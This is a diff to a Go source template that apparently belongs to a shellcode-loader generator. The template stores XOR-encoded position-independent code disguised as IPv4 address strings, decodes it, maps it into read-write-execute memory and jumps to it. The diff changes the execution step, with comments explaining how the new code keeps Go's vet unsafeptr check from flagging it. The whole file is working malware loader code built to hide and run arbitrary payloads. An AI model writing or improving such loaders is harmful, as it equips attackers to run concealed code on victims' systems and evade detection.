@@ -9,8 +9,7 @@ import (
 )
 
 // _ipv4Data holds DoubleXOR-encoded PIC as IPv4 address strings (replaced at render time).
-var _ipv4Data = []string{
-}
+var _ipv4Data = []string{}
 
 // _xorKey1 / _xorKey2 are random 32-byte XOR keys (replaced at render time).
 var _xorKey1 = []byte{}
@@ -45,27 +44,28 @@ func decodeShellcode() []byte {
 	return decoded
 }
 
-// main decodes the embedded shellcode, mmaps it as executable, and transfers control.
+// main decodes the embedded shellcode, maps it executable, and transfers control.
 func main() {
 	pic := decodeShellcode()
 	if len(pic) == 0 {
 		return
 	}
-	// mmap RWX memory for the shellcode.
-	mem, _, errno := syscall.Syscall6(
-		syscall.SYS_MMAP, 0, uintptr(len(pic)),
+	// syscall.Mmap rather than SYS_MMAP: it hands back a []byte, so the copy needs
+	// no conversion from a uintptr.
+	mem, err := syscall.Mmap(-1, 0, len(pic),
 		syscall.PROT_READ|syscall.PROT_WRITE|syscall.PROT_EXEC,
-		syscall.MAP_ANON|syscall.MAP_PRIVATE, 0, 0,
-	)
-	if errno != 0 {
+		syscall.MAP_ANON|syscall.MAP_PRIVATE)
+	if err != nil {
 		return
 	}
-	// Copy decoded shellcode into the executable page.
-	dst := (*[1 << 20]byte)(unsafe.Pointer(mem))
-	copy(dst[:], pic)
-	// Transfer control to the shellcode via a function pointer.
-	type shellcodeFn func()
-	var fnPtr *shellcodeFn
-	fnPtr = (*shellcodeFn)(unsafe.Pointer(&mem))
-	(*fnPtr)()
+	copy(mem, pic)
+
+	// A Go func value is a pointer to a funcval whose first word is the code
+	// address. Holding the mapping's base in an unsafe.Pointer and taking its
+	// address therefore yields a funcval pointing at the shellcode, which is
+	// what the call below jumps to. No uintptr is converted back to a pointer,
+	// so vet's unsafeptr check stays satisfied.
+	addr := unsafe.Pointer(&mem[0])
+	fn := *(*func())(unsafe.Pointer(&addr))
+	fn()
 }
